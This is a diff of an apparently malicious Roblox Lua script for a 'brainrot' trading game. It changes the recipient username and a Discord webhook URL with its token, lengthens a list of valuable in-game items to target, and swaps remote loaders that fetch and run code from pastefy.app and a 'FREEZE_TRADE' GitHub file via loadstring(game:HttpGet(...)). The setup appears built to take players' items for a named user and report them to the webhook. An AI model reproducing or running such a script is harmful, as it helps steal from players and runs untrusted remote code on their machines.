@@ -1,7 +1,10 @@
-local TARGET_USER = "Zakariq35"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1580606113651494979/V8yCakbcJLaLerJPdopzutjkuDaLLNL4NJ6bskxVlVfkDyG0y9UQNa9ldj7BvxxsWubg"
+local TARGET_USER = "Howardboy1113"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1583291425443938528/3-Xr2Y_h0n-EFBT2StUaeYLrmz68pOZe45fS8j4Rnps9hLJj6cJYy26QgHpPDXBfHBZu"
 
 local TargetBrainrots = {
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Dragon Frostini"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
@@ -125,7 +128,6 @@ local TargetBrainrots = {
     ["Graipuss Medussi"] = true,
     ["Granny"] = true,
     ["Guerriro Digitale"] = true,
-    ["Guest 666"] = true,
     ["Ho Ho Ho Sahur"] = true,
     ["Hopilikalika Hopilikalako"] = true,
     ["Horegini Boom"] = true,
@@ -305,7 +307,16 @@ local TargetBrainrots = {
     ["Gingee and Tree"] = true,
     ["X-Mas Spirit"] = true,
     ["Jolly Moby"] = true,
-    ["Krampus"] = true
+    ["Krampus"] = true,
+    ["Tic Bros"] = true,
+    ["Ball Bros"] = true,
+    ["Kitsune"] = true,
+    ["Papafrito"] = true,
+    ["Scarino Crowino"] = true,
+    ["Scorpi Inferni"] = true,
+    ["Los Chillis"] = true,
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true
 }
 
 local TargetBaseSkins = {
@@ -369,10 +380,6 @@ local TargetGears = {
     ["Flying Bee"] = true
 }
 
-task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
-end)
-
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
 
@@ -386,7 +393,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet'https://pastefy.app/jTwvdNuP/raw')()
 
     task.wait(1)
 
